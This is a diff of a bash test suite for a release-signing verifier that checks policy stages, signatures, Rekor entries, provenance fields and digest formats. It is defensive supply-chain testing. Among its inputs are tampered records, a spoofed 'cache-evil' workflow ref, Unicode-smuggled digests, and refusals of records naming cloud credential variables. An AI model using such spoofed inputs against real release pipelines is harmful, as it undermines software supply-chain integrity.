-rc=0; mkpol policy.json || rc=$?; mkpol policy-otherkey.json "$work/keys-other" || true; [ "$rc" = 0 ] && ok "002-AC2 policy for v0.3.0 is made from the template and the key manifest" || bad "002-AC2 policy make (exit $rc: $(head -c 200 "$work/err" | tr '\n' ' '))"
+rc=0
+mkpol policy.json \
+  || rc=$?
+mkpol policy-otherkey.json "$work/keys-other" \
+  || true
+[ "$rc" = 0 ] \
+  && ok "002-AC2 policy for v0.3.0 is made from the template and the key manifest" \
+  || bad "002-AC2 policy make (exit $rc: $(head -c 200 "$work/err" | tr '\n' ' '))"
 python3 - "$work/policy.json" "$work/rel.pub" "$work/rekor.pub" 2> /dev/null <<'PY' && ok "002-AC2 the policy holds the tag, the ref, the repository, the stage names, the release key (key_id = sha256 of its DER) and the pinned Rekor key, and no certificate, timestamp or issuer field" || bad "002-AC2 policy shape"
 import hashlib, json, subprocess, sys
 p = json.load(open(sys.argv[1])); pub = open(sys.argv[2]).read()
 der = subprocess.run(["openssl", "pkey", "-pubin", "-in", sys.argv[2], "-outform", "DER"], capture_output=True, check=True).stdout
-assert p == {"tag": "v0.3.0", "ref": "refs/tags/v0.3.0", "repository": "fosterstack/cache", "stages": ["build", "sign", "rebuild", "check", "release"],
+assert p == {"tag": "v0.3.0", "ref": "refs/tags/v0.3.0", "repository": "fosterstack/cache",
+             "stages": ["build", "sign", "release"],
              "release_key": {"key_id": hashlib.sha256(der).hexdigest(), "public_key": pub}, "rekor_public_key": open(sys.argv[3]).read()}, p
 PY
+# REQ-REL-017-AC12: the committed release policy template has no rebuild stage; a policy made from it names build, sign, check and release only, and a rebuild stage is refused
+rc=0; run policy make --template "$root/.github/policy/release-policy.template.json" --tag v0.4.0 --out "$work/policy-real.json" || rc=$?
+if [ "$rc" = 0 ] \
+  && polcheck "$work/policy-real.json" 'stages=["build","sign","release"]'
+then ok \
+  "REL-017-AC12 the policy of the committed template has the stages build, sign and release, no rebuild, no check"
+else bad \
+  "REL-017-AC12 the committed template's policy stages are not build, sign and release (exit $rc)"
+fi
+expect_refuse "REL-017-AC12 a record is refused for the stage rebuild: it is no stage of the release policy" "rebuild|policy" verify --policy "$work/policy.json" --stage rebuild --record "$work/rebuild_coll.json"
+expect_refuse "REL-017-AC12 a record is refused for the stage rebuild under the policy made from the committed template" "rebuild|policy" verify --policy "$work/policy-real.json" --stage rebuild --record "$work/rebuild_coll.json"
+expect_refuse "REL-017-AC12 a record is refused for the stage check under the policy made from the committed template" \
+  "check|policy" verify --policy "$work/policy-real.json" --stage check --record "$work/check_coll.json"
 expect_refuse "002-AC2 a key manifest signed by another root is refused before any policy is written" "manifest|signature" policy make --template "$work/keys-otherroot/template.json" --tag v0.3.0 --out "$work/policy-bad.json"
 [ ! -e "$work/policy-bad.json" ] && ok "002-AC2 a refused manifest leaves no policy file" || bad "002-AC2 a policy file exists after a refused manifest"
 expect_ok     "002-AC2 sign provenance made at the policy's ref is accepted as stage sign" verify $(V) --stage sign $(rec sign_prov)
@@ -1190,15 +1296,22 @@ expect_refuse "002-AC2 round 5 B2a: refs/heads/release/v0.3 is refused" "ref|ref
 # ---- the key binds every record: the signature, by the release key of the manifest, over the PAE --------------------
 expect_ok     "KEY a Build collection signed by the release key is accepted" verify $(V) --stage build $(rec build_coll)
 expect_refuse "KEY provenance signed by a key the manifest does not name is refused" "signature" verify $(V) --stage sign $(rec sign_otherkey)
-for s in build rebuild check; do
+for s in build; do
   expect_refuse "KEY a $s record signed by a key the manifest does not name is refused" "$s|signature" verify $(V) --stage $s $(rec ${s}_coll_otherkey)
   expect_refuse "KEY a $s record signed by the building job's own throwaway key is refused: it is not signed by the manifest key" "$s|signature|manifest key" verify $(V) --stage $s $(rec ${s}_coll_throwaway)
 done
+expect_refuse "KEY a scanners record signed by a key the manifest does not name is refused as a record of stage build" \
+  "build|signature" verify $(V) --stage build $(rec check_coll_otherkey)
+expect_refuse \
+  "KEY a scanners record signed by the building job's own throwaway key is refused as a record of stage build" \
+  "build|signature|manifest key" verify $(V) --stage build $(rec check_coll_throwaway)
 expect_refuse "KEY provenance signed by the throwaway key is refused with the same plain reason" "signature|manifest key" verify $(V) --stage sign $(rec sign_throwaway)
-expect_refuse "KEY stage-start rebuild <- build refuses a Build record signed by the throwaway key" "build|signature|manifest key" $(ST rebuild build) $(rec build_coll_throwaway) --digests "$work/digests.json"
+expect_refuse "KEY stage-start sign <- build refuses a Build record signed by the throwaway key" \
+  "build|signature|manifest key" $(ST sign build) $(rec build_coll_throwaway) --digests "$work/digests.json"
 # group 2: every flow that reads a record asks for its Rekor entry, and refuses, naming Rekor, when it is not there
 expect_refuse "REKOR verify: a Build record with no entries file is refused, naming Rekor" "rekor" verify $(V) --stage build $(rec build_coll_norekor)
-expect_refuse "REKOR stage-start: the previous stage's record with no entries file is refused, naming Rekor" "rekor" $(ST rebuild build) $(rec build_coll_norekor) --digests "$work/digests.json"
+expect_refuse "REKOR stage-start: the previous stage's record with no entries file is refused, naming Rekor" "rekor" \
+  $(ST sign build) $(rec build_coll_norekor) --digests "$work/digests.json"
 expect_refuse "KEY tamper: payload changed after signing is refused" "signature" verify $(V) --stage sign $(rec sign_tamper_payload)
 expect_refuse "KEY tamper: signature bytes altered is refused" "signature" verify $(V) --stage sign $(rec sign_tamper_sig)
 expect_refuse "KEY an unsigned record (no signature at all) is refused" "signature" verify $(V) --stage sign $(rec sign_unsigned)
@@ -1219,7 +1332,8 @@ expect_guard() { local l=$1; shift; local rc=0 b a; b=$(ls -A "$work/kl1" | md5s
   if [ "$rc" = 1 ] && [ "$b" = "$a" ] && ! crashed; then ok "$l [$(head -n 1 "$work/err" | head -c 150)]"
   else bad "$l (exit $rc, wanted 1 with nothing written beside the record; $(head -c 200 "$work/err" | tr '\n' ' '))"; fi; }
 expect_guard "KL-1 guard: verify given a keyless bundle as the record exits 1 and writes nothing (a bundle is not its input)" verify $(V) --stage sign --record "$work/kl1/keyless.bundle.json"
-expect_guard "KL-1 guard: stage-start given a keyless bundle as the record exits 1 and writes nothing" $(ST rebuild build) --record "$work/kl1/keyless.bundle.json" --digests "$work/digests.json"
+expect_guard "KL-1 guard: stage-start given a keyless bundle as the record exits 1 and writes nothing" \
+  $(ST sign build) --record "$work/kl1/keyless.bundle.json" --digests "$work/digests.json"
 expect_refuse "KEY a keyid that is not a string is refused" "envelope|keyid" verify $(V) --stage sign $(rec sign_keyid_num)
 expect_refuse "KEY a signature entry with a field the form does not have is refused" "envelope|note" verify $(V) --stage sign $(rec sign_extra_field)
 expect_ok     "KEY the keyid is never used to find a key: a record whose keyid names another reference is judged by its signature alone" verify $(V) --stage sign --record "$work/sign_prov_keyid_other.json"
@@ -1228,7 +1342,7 @@ expect_ok     "KEY the keyid is never used to find a key: a record whose keyid n
 # ---- REQ-CHAIN-001-AC4: provenance only as the Sign stage's record, the record type bound to the stage ------------------
 expect_ok     "001-AC4 provenance under release.yml@tag (the sign jobs' file) is accepted" verify $(V) --stage sign $(rec sign_prov)
 expect_refuse "001-AC4 provenance presented as stage build's record is refused (type is bound to the stage)" "provenance" verify $(V) --stage build $(rec build_as_sign)
-for s in rebuild check release; do
+for s in release; do
   expect_refuse "001-AC4 provenance presented as stage $s's record is refused (type is bound to the stage)" "provenance" verify $(V) --stage $s $(rec ${s}_as_sign)
 done
 expect_refuse "001-AC4 a Witness collection signed by Sign is refused (Sign signs provenance only)" "predicate" verify $(V) --stage sign $(rec sign_coll)
@@ -1239,7 +1353,20 @@ for _c in $(cat "$work/subj-bad.txt"); do
   expect_refuse "001-AC4 a signed, logged provenance whose subject is malformed ($_c) is refused at sign, naming subject" "sign|subject" verify $(V) --stage sign $(rec sign_subj_$_c)
   expect_refuse "001-AC4 a signed Witness collection whose subject is malformed ($_c) is refused at build, naming subject" "build|subject" verify $(V) --stage build $(rec build_subj_$_c)
 done
-expect_ok "001-AC4 control: a provenance with well-formed subjects (sha256, sha512, sha1) is accepted" verify $(V) --stage sign $(rec sign_subj_ok)
+expect_ok "001-AC4 control: a provenance with well-formed subjects (sha256, sha384, sha512, sha1) is accepted" \
+  verify $(V) --stage sign $(rec sign_subj_ok)
+for _c in sha1short:sha1:40 sha1long:sha1:40 sha1upper:sha1:40 sha1uni:sha1:40 \
+          sha384short:sha384:96 sha384long:sha384:96 \
+          sha384upper:sha384:96 sha384nothex:sha384:96 sha384uni:sha384:96 sha512short:sha512:128 \
+          sha512long:sha512:128 sha512upper:sha512:128 sha512uni:sha512:128 short:sha256:64 long:sha256:64 \
+          upper:sha256:64 nothex:sha256:64 \
+          sha256uni:sha256:64 sha256wide:sha256:64 sha256nl:sha256:64; do
+  IFS=: read -r _k _a _n <<< "$_c"
+  expect_refuse "001-AC4 a subject digest of the kind '$_k' is refused with the length of its algorithm" \
+    "sign|a $_a digest is not $_n lowercase hex characters" verify $(V) --stage sign $(rec sign_subj_$_k)
+  expect_refuse "001-AC4 a collection subject digest of the kind '$_k' is refused with the length of its algorithm" \
+    "build|a $_a digest is not $_n lowercase hex characters" verify $(V) --stage build $(rec build_subj_$_k)
+done
 expect_ok "001-AC4 control: a collection whose subject carries a gitoid digest beside sha256 is accepted" verify $(V) --stage build $(rec build_subj_ok)
 expect_refuse "001-AC4 a statement _type other than in-toto Statement v0.1 or v1 is refused (pinned)" "predicate|statement type" verify $(V) --stage sign $(rec sign_type_v02)
 expect_refuse "001-AC4 a predicateType that is not a string is refused (pinned)" "predicate" verify $(V) --stage sign $(rec sign_ptype_num)
@@ -1257,11 +1384,33 @@ expect_refuse "007-AC15 verify refuses a signed record whose environment names S
 expect_refuse "R2 verify refuses a signed record whose environment names AWS_WEB_IDENTITY_TOKEN_FILE (the token file path of the AWS SDK)" "build|aws_web_identity_token_file" verify $(V) --stage build $(rec build_env_awstokfile)
 expect_refuse "R2 verify refuses a signed record whose environment names AWS_ROLE_ARN (both AWS variables are sensitive keys, so no record may hold them)" "build|aws_role_arn" verify $(V) --stage build $(rec build_env_awsrole)
 expect_ok "004-AC8 control: a signed Build record with an ordinary environment variable passes verify" verify $(V) --stage build $(rec build_env_clean)
-expect_refuse "004-AC8 stage-start refuses the same record as the previous stage's" "build|actions_id_token_request_custom" $(ST rebuild build) $(rec build_env_custom) --digests "$work/digests.json"
+expect_refuse "004-AC8 stage-start refuses the same record as the previous stage's" \
+  "build|actions_id_token_request_custom" $(ST sign build) $(rec build_env_custom) --digests "$work/digests.json"
 expect_ok     "003-AC2 the Witness collection type (Statement v0.1, as Witness writes it) is allowed" verify $(V) --stage build $(rec build_coll)
 expect_ok     "003-AC2 the Witness collection type in a Statement v1 is allowed" verify $(V) --stage build $(rec build_coll_v1)
 expect_ok     "003-AC2 SLSA provenance v1 is allowed" verify $(V) --stage sign $(rec sign_prov)
-expect_ok     "003-AC2 the Witness policy payloadType is allowed (stage release)" verify $(V) --stage release $(rec release_policy)
+expect_refuse "003-AC2 the policy payloadType is refused as not allowed (stage release)" "predicate|not allowed" \
+  verify $(V) --stage release $(rec release_policy)
+expect_refuse "003-AC2 the Witness policy payloadType is refused as not allowed (stage build)" "predicate|not allowed" \
+  verify $(V) --stage build $(rec build_policy)
+expect_refuse "003-AC2 the Witness policy payloadType is refused as not allowed (stage sign)" "predicate|not allowed" \
+  verify $(V) --stage sign $(rec release_policy)
+python3 -I - "$cv" > "$work/polt.out" 2>&1 <<'PY' \
+  && ok "003-AC2 POLT is gone; check_record_type refuses the policy payloadType as not allowed" \
+  || bad "POLT/check_record_type: $(head -c 300 "$work/polt.out")"
+import importlib.util, sys
+spec = importlib.util.spec_from_file_location("chain_verify", sys.argv[1])
+mod = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mod)
+assert not hasattr(mod, "POLT"), "POLT is still defined"
+for stage in ("build", "sign", "release"):
+    try:
+        mod.check_record_type(stage, {}, "https://witness.testifysec.com/policy/v0.1", b"{}")
+    except mod.Refuse as ex:
+        assert "not allowed" in str(ex), str(ex)
+    else:
+        raise AssertionError("accepted at " + stage)
+PY
 expect_refuse "003-AC2 an in-toto release Statement is not the signed policy and is refused" "predicate" verify $(V) --stage release $(rec release_stmt_policy)
 expect_refuse "003-AC2 the policy type presented by stage build is refused" "predicate|policy" verify $(V) --stage build $(rec build_policy)
 for c in madeup ours ours_style v02 plural oldhost slash upper prefix slsa_slash; do
@@ -1271,7 +1420,8 @@ done
 # ---- REQ-CHAIN-001-AC2: Sign takes Build's digests (a FILE), checked against Build's VERIFIED record ----------------------
 # The record binds the digest file by the sha256 of its bytes (the real product subject file:digests.json); the file's CONTENT is
 # then judged on its own, so the format cases below are attested by their own collections and equality cannot be what refuses them.
-S() { echo sign --check --items "$work/items.json" --build-record "$work/${1:-build_coll}.json" --policy "$work/policy.json" --out "$work/out-$RANDOM$RANDOM$RANDOM"; }
+S() { echo sign --check --items "$work/items.json" --build-record "$work/${1:-build_coll}.json" \
+  --policy "$work/policy.json" --out "$work/out-$RANDOM$RANDOM$RANDOM"; }
 expect_ok     "001-AC2 a digest file whose bytes Build's record attests is accepted (and signed)" $(S) --digests "$work/digests.json"
 for c in other:"a digest that differs" extra:"an extra entry" subset:"a missing entry" swapped:"two names with their values swapped"; do
   expect_refuse "001-AC2 ${c#*:} (other bytes than Build attested) is refused" "digest|!signature|!identity|!timestamp" $(S) --digests "$work/digests-${c%%:*}.json"
@@ -1293,7 +1443,9 @@ for c in sha512:"a sha512 value" 63:"63 hex characters" upper:"upper-case hex" n
          hex65:"65 hex characters (an unanchored end)" newline:"a trailing newline after the hex" prefixed:"a path prefix before sha256: (search instead of match)" \
          emptyname:"an empty name" underscorename:"a name of one underscore" emptyobj:"an empty object (a provenance with zero subjects)" \
          newlinename:"a trailing newline after a name" unicodename:"a non-ASCII letter in a name (\\w instead of [a-z])" unicodehex:"Arabic-Indic digits as hex (\\d instead of [0-9])" \
-         fullwidthhex:"full-width letters as hex"; do
+         fullwidthhex:"full-width letters as hex" nopfx:"64 hex with no sha256: prefix" \
+         nohex:"sha256: and nothing after it" \
+         upperpfx:"an upper-case SHA256: prefix" sha1pfx:"the prefix sha1: before 64 hex"; do
   expect_refuse "001-AC2 Build attests the file AS IT IS and the content is still refused: ${c#*:}" "format" $(S build_coll_${c%%:*}) --digests "$work/digests-${c%%:*}.json"
 done
 expect_refuse "001-AC2 Build's record unsigned is refused before the digests are read" "build|signature" $(S build_coll_unsigned) --digests "$work/digests.json"
@@ -1302,7 +1454,8 @@ expect_refuse "001-AC2 Build's record of another type (made up) is refused" "bui
 expect_refuse "001-AC2 Build's record presented as the signed policy type is refused" "build|predicate|policy" $(S build_policy) --digests "$work/digests.json"
 # the sign side (rule 52: Sign WRITES the provenance only after the check passes), with a fake aws on PATH and the Rekor shim on PYTHONPATH
 mkdir -p "$work/sd"
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/ok" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/ok" || rc=$?
 if [ -f "$work/kmssign-argv.log" ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] && grep -E -q "$ARGV_RE" "$work/kmssign-argv.log" \
    && ! grep -E -q -- '--identity-token|--sk|--output-key|--use-signing-config|--fulcio|--rekor|--tlog-upload|--insecure|arn:aws' "$work/kmssign-argv.log" && [ -s "$work/sd/ok/provenance.bundle.json" ]; then
   ok "001-AC3 sign asks KMS to sign exactly once: 'aws kms sign --key-id alias/fosterstack-release-signing --message fileb://DIGEST --message-type DIGEST --signing-algorithm RSASSA_PKCS1_V1_5_SHA_256', with no token, endpoint or ARN, and writes the bundle"
@@ -1324,23 +1477,59 @@ assert env["signatures"] and env["payloadType"] == "application/vnd.in-toto+json
 # a real SLSA v1 predicate, not {}: buildDefinition and runDetails.builder.id (the Sign workflow identity)
 pr = st["predicate"]; assert pr.get("buildDefinition") and pr["runDetails"]["builder"]["id"].endswith("/.github/workflows/release.yml@refs/tags/v0.3.0"), pr
 PY
-# rc-2 R1a (Fable R1 part a): `sign` writes GITHUB_SHA and GITHUB_RUN_ID into the signed provenance, so it refuses what is not a 40-hex commit or a run number, naming which, before KMS is asked to sign
-SGN() { echo sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
+# rc-2 R1a (Fable R1 part a): `sign` writes RELEASE_COMMIT and GITHUB_RUN_ID into the signed provenance, so it refuses
+# what is not a 40-hex commit or a run number, naming which, before KMS is asked to sign
+SGN() { echo sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/$1"; }
 for _w in "fosterstack/cache-evil/.github/workflows/release.yml@refs/tags/v0.3.0" "fosterstack/cache/.github/workflows/prerelease.yml@refs/tags/v0.3.0" "fosterstack/cache/.github/workflows/release.yml@refs/tags/v0.3.1" ""; do
   GITHUB_WORKFLOW_REF="$_w" expect_refuse "Q2b sign refuses to write a provenance when GITHUB_WORKFLOW_REF is '$_w'" "workflow" $(SGN wfref-${#_w}-$RANDOM)
 done
-GITHUB_SHA="" GITHUB_RUN_ID=424242 expect_refuse "R1a an empty GITHUB_SHA is refused by sign, naming it" "github_sha" $(SGN r1a-empty)
+RELEASE_COMMIT="" GITHUB_RUN_ID=424242 expect_refuse "R1a an empty RELEASE_COMMIT is refused by sign, naming it" \
+  "commit" $(SGN r1a-empty)
 [ ! -e "$work/sd/r1a-empty" ] && ok "R1a r1a-empty: no output folder was made" || bad "R1a r1a-empty: an output folder exists"
-GITHUB_SHA=0123456789abcdef GITHUB_RUN_ID=424242 expect_refuse "R1a a short GITHUB_SHA is refused by sign, naming it" "github_sha" $(SGN r1a-short)
+RELEASE_COMMIT=0123456789abcdef GITHUB_RUN_ID=424242 expect_refuse \
+  "R1a a short RELEASE_COMMIT is refused by sign, naming it" "commit" $(SGN r1a-short)
 [ ! -e "$work/sd/r1a-short" ] && ok "R1a r1a-short: no output folder was made" || bad "R1a r1a-short: an output folder exists"
-GITHUB_SHA=0123456789ABCDEF0123456789ABCDEF01234567 GITHUB_RUN_ID=424242 expect_refuse "R1a an upper-case GITHUB_SHA is refused by sign, naming it" "github_sha" $(SGN r1a-upper)
+RELEASE_COMMIT=0123456789ABCDEF0123456789ABCDEF01234567 GITHUB_RUN_ID=424242 expect_refuse \
+  "R1a an upper-case RELEASE_COMMIT is refused by sign, naming it" "commit" $(SGN r1a-upper)
 [ ! -e "$work/sd/r1a-upper" ] && ok "R1a r1a-upper: no output folder was made" || bad "R1a r1a-upper: an output folder exists"
+RELEASE_COMMIT= GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 expect_refuse \
+  "R1a a RELEASE_COMMIT that is unset is refused even with a valid GITHUB_SHA: nothing reads GITHUB_SHA" "commit" \
+  $(SGN r1a-unset)
+[ ! -e "$work/sd/r1a-unset" ] \
+  && ok "R1a r1a-unset: no output folder was made" \
+  || bad "R1a r1a-unset: an output folder exists"
 GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID="" expect_refuse "R1a an empty GITHUB_RUN_ID is refused by sign, naming it" "github_run_id" $(SGN r1a-noid)
 [ ! -e "$work/sd/r1a-noid" ] && ok "R1a r1a-noid: no output folder was made" || bad "R1a r1a-noid: an output folder exists"
 GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=42a expect_refuse "R1a a GITHUB_RUN_ID that is not digits is refused by sign, naming it" "github_run_id" $(SGN r1a-badid)
 [ ! -e "$work/sd/r1a-badid" ] && ok "R1a r1a-badid: no output folder was made" || bad "R1a r1a-badid: an output folder exists"
-# the provenance says what was built from which source in which run (SLSA v1 buildDefinition / runDetails), from GitHub's own variables
-GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=424242 run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/meta" || true
+CD_UNI=$(python3 -c 'print("\u0663")'); CD_WIDE=$(python3 -c 'print("\uff41")'); CD_DIG=$(python3 -c 'print("\uff11")')
+CD_UNI40=$(python3 -c 'print("\u0663" * 40)')
+for _c in short:0123456789abcdef0123456789abcdef0123456 long:0123456789abcdef0123456789abcdef012345678 \
+          upper:0123456789ABCDEF0123456789ABCDEF01234567 nothex:g123456789abcdef0123456789abcdef01234567 \
+          uni:$CD_UNI40 wide:${CD_WIDE}123456789abcdef0123456789abcdef01234567; do
+  RELEASE_COMMIT=${_c#*:} expect_refuse "CD sign: RELEASE_COMMIT of the kind '${_c%%:*}' is refused" \
+    "commit|provenance: release_commit is not a 40-hex commit" $(SGN cd-commit-${_c%%:*})
+  [ ! -e "$work/sd/cd-commit-${_c%%:*}" ] && ok "CD cd-commit-${_c%%:*}: no output folder was made" \
+    || bad "CD cd-commit-${_c%%:*}: an output folder exists"
+done
+RELEASE_COMMIT=ffffffffffffffffffffffffffffffffffffffff expect_ok "CD sign: a RELEASE_COMMIT of f only is accepted" \
+  $(SGN cd-commit-f)
+RELEASE_COMMIT=0000000000000000000000000000000000000000 expect_ok "CD sign: a RELEASE_COMMIT of zeros is accepted" \
+  $(SGN cd-commit-0)
+for _c in 12 0 1234567890; do
+  GITHUB_RUN_ID=$_c expect_ok "CD sign: a GITHUB_RUN_ID of '$_c' is accepted" $(SGN cd-run-$_c)
+done
+for _c in 1x -1 +1 1.5 1_0 "$CD_UNI" "$CD_DIG" 1"$CD_UNI"; do
+  GITHUB_RUN_ID=$_c expect_refuse "CD sign: a GITHUB_RUN_ID of '$_c' is refused" \
+    "github_run_id|provenance: github_run_id is not a run number (digits)" $(SGN cd-runbad-${#_c}-$RANDOM)
+done
+# the provenance says what was built from which source in which run (SLSA v1 buildDefinition / runDetails), from
+# RELEASE_COMMIT (GITHUB_SHA, set to another commit here, is not read) and GitHub's run number
+RELEASE_COMMIT=0123456789abcdef0123456789abcdef01234567 GITHUB_SHA=ffffffffffffffffffffffffffffffffffffffff \
+  GITHUB_RUN_ID=424242 run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy \
+  "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/meta" \
+  || true
 python3 - "$work/sd/meta" <<'PY' 2> /dev/null && ok "001-AC2 the provenance names the source commit and the run (resolvedDependencies gitCommit, invocationId = the run URL) and the Sign workflow as builder" || bad "001-AC2 the provenance lacks the commit or the run"
 import base64, json, os, sys
 st = json.loads(base64.b64decode(json.load(open(os.path.join(sys.argv[1], "provenance.json")))["payload"]))
@@ -1349,6 +1538,13 @@ dep = pr["buildDefinition"]["resolvedDependencies"]
 assert dep and dep[0]["digest"]["gitCommit"] == "0123456789abcdef0123456789abcdef01234567", dep
 assert pr["runDetails"]["metadata"]["invocationId"].endswith("/fosterstack/cache/actions/runs/424242"), pr["runDetails"]
 assert pr["buildDefinition"]["externalParameters"]["workflow"].endswith("/.github/workflows/release.yml@refs/tags/v0.3.0"), pr["buildDefinition"]
+PY
+python3 - "$work/sd/meta" <<'PY' 2> /dev/null && ok "R7 the provenance of the pushed-tag start names its source git+https://github.com/fosterstack/cache@refs/tags/v0.3.0 and keeps the run's own ref" || bad "R7 the provenance of the pushed-tag start names another source uri"
+import base64, json, os, sys
+st = json.loads(base64.b64decode(json.load(open(os.path.join(sys.argv[1], "provenance.json")))["payload"]))
+bd = st["predicate"]["buildDefinition"]
+assert bd["resolvedDependencies"][0]["uri"] == "git+https://github.com/fosterstack/cache@refs/tags/v0.3.0", bd["resolvedDependencies"]
+assert bd["externalParameters"]["ref"] == "refs/tags/v0.3.0", bd["externalParameters"]
 PY
 # 0707 fix 4: the signed provenance names the four SBOMs (byproducts), from items.json, which Sign binds to Build's verified record. This is an input Sign did not read before.
 python3 - "$work/sd/meta" "$work/items.json" <<'PY' 2> /dev/null && ok "0707-fix4 the provenance lists the four SBOMs of items.json as byproducts, sorted by name, with their sha256" || bad "0707-fix4 the byproducts of the provenance are not the four SBOM digests of items.json"
@@ -1361,7 +1557,8 @@ PY
 # a copy of the fixtures' folder per refusal, changed in one way
 mkitems() { # mkitems NAME: $work/it-NAME/ holds digests.json and items.json copies
   mkdir -p "$work/it-$1" && cp "$work/digests.json" "$work/it-$1/digests.json" && cp "$work/items.json" "$work/it-$1/items.json"; }
-SGI() { echo sign --check --items "${3:-$work/it-$1/items.json}" --build-record "$work/${2:-build_coll}.json" --policy "$work/policy.json" --digests "$work/it-$1/digests.json" --out "$work/sd/$1"; }
+SGI() { echo sign --check --items "${3:-$work/it-$1/items.json}" --build-record "$work/${2:-build_coll}.json" \
+  --policy "$work/policy.json" --digests "$work/it-$1/digests.json" --out "$work/sd/$1"; }
 mkdir -p "$work/it-none" && cp "$work/digests.json" "$work/it-none/digests.json"
 GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=424242 expect_refuse "0707-fix4 a missing --items file is refused by sign, naming --items" "sign|--items" $(SGI none)
 [ ! -e "$work/sd/none" ] && ok "0707-fix4 none: no output folder was made" || bad "0707-fix4 none: an output folder exists"
@@ -1380,6 +1577,11 @@ for miss in modules-sbom-fips modules-sbom-standard sbom-fips sbom-production; d
 done
 mkitems bad; cp "$work/items-badsbom.json" "$work/it-bad/items.json"
 GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=424242 expect_refuse "0707-fix4 an SBOM entry that is not sha256:<64 lower-case hex> is refused, naming it" "sign|sbom-fips" $(SGI bad si_bad)
+for k in 63 65 upper nopfx uni nl; do
+  mkitems "bad$k"; cp "$work/items-bad-$k.json" "$work/it-bad$k/items.json"
+  expect_refuse "CD sign --check: an SBOM entry of the kind '$k' (not sha256:<64 lower-case hex>) is refused" \
+    "sign|sbom-fips|sha256:<64 lower-case hex>" $(SGI "bad$k" "si_bad_$k")
+done
 mkitems dup; cp "$work/items-dupkey.json" "$work/it-dup/items.json"
 GITHUB_SHA=0123456789abcdef0123456789abcdef01234567 GITHUB_RUN_ID=424242 expect_refuse "0707-fix4 an items.json with a duplicate key is refused" "sign|duplicate key" $(SGI dup si_dup)
 # the input is named: a different items.json sits beside digests.json, the one Build's record holds comes in through --items
@@ -1414,9 +1616,11 @@ PY
 expect_ok     "001-AC4 the provenance Sign itself wrote verifies as stage sign (the bundle shape and the verify shape agree)" verify $(V) --stage sign --record "$work/sd/ok/provenance.json"
 expect_ok     "001-AC5 positive-control shape: verify --stage sign --record <Sign's output> --policy P is accepted" verify --stage sign --record "$work/sd/ok/provenance.json" --policy "$work/policy.json"
 expect_ok     "003-AC1 and release <- sign accepts Sign's own output for exactly the digests it signed" $(ST release sign) --record "$work/sd/ok/provenance.json" --digests "$work/digests.json"
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll_tampered.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/bad" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll_tampered.json" \
+  --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/bad" || rc=$?
 if [ "$rc" = 1 ] && [ -z "$(ls -A "$work/sd/bad" 2> /dev/null)" ] && [ ! -s "$work/kmssign-argv.log" ]; then ok "001-AC2 a failed check writes NOTHING to the output folder and never asks KMS to sign"; else bad "001-AC2 a failed check left output or called cosign (exit $rc)"; fi
-rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests-other.json" --out "$work/sd/bad2" || rc=$?
+rc=0; run sign --check --items "$work/items.json" --build-record "$work/build_coll.json" \
+  --policy "$work/policy.json" --digests "$work/digests-other.json" --out "$work/sd/bad2" || rc=$?
 if [ "$rc" = 1 ] && [ -z "$(ls -A "$work/sd/bad2" 2> /dev/null)" ] && [ ! -s "$work/kmssign-argv.log" ]; then ok "001-AC2 replay: provenance is not written, and KMS is not asked to sign, for digests Build did not attest"; else bad "001-AC2 replay with other digests wrote output (exit $rc)"; fi
 rc=0; run sign --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json" --digests "$work/digests.json" --out "$work/sd/nocheck" || rc=$?
 if [ "$rc" = 1 ] && ! crashed && [ -z "$(ls -A "$work/sd/nocheck" 2> /dev/null)" ] && [ ! -s "$work/kmssign-argv.log" ]; then ok "001-AC2 sign without --check is not a mode: it refuses, asks KMS for nothing and writes nothing"; else bad "001-AC2 sign without --check wrote output (exit $rc)"; fi
@@ -1432,7 +1636,8 @@ GITHUB_REF= GITHUB_EVENT_NAME=push expect_refuse "001-AC2 template mode with no 
 # record
 TPR() { echo sign --check --items "$work/items.json" --build-record "$work/$1.json" --template "$work/template.json" \
   --digests "$work/digests.json" --out "$work/sd/$2"; }
-CBR() { echo check-build-record --build-record "$work/$1.json" --template "$work/template.json" --digests "$work/digests.json"; }
+CBR() { echo sign --check --items "$work/items.json" --out "$work/sd/cbr-$RANDOM$RANDOM" \
+  --digests "$work/${2:-digests}.json" --build-record "$work/$1.json"; }
 for t in v0.3.0-RC1 v0.3.0-rc v0.3.0-rc1x v0.3.0-rc.1 v0.3.0rc1 v0.3.0-rc1-rc1 v0.3.0-1rc1 v0.3.0-rc-1 v0.3-rc1; do
   # the spelling of a tag is not judged here (REQ-CHAIN-004-AC20): the policy takes the tag as given, and Sign refuses it only because Build's record (v0.3.0) is for another ref
   GITHUB_REF=refs/tags/$t GITHUB_EVENT_NAME=push expect_refuse "001-AC2/rc: the ref $t is not Build's ref: Sign's check of Build's record refuses it (not by a grammar of its own)" "ref" $(TPR build_coll tagnm)
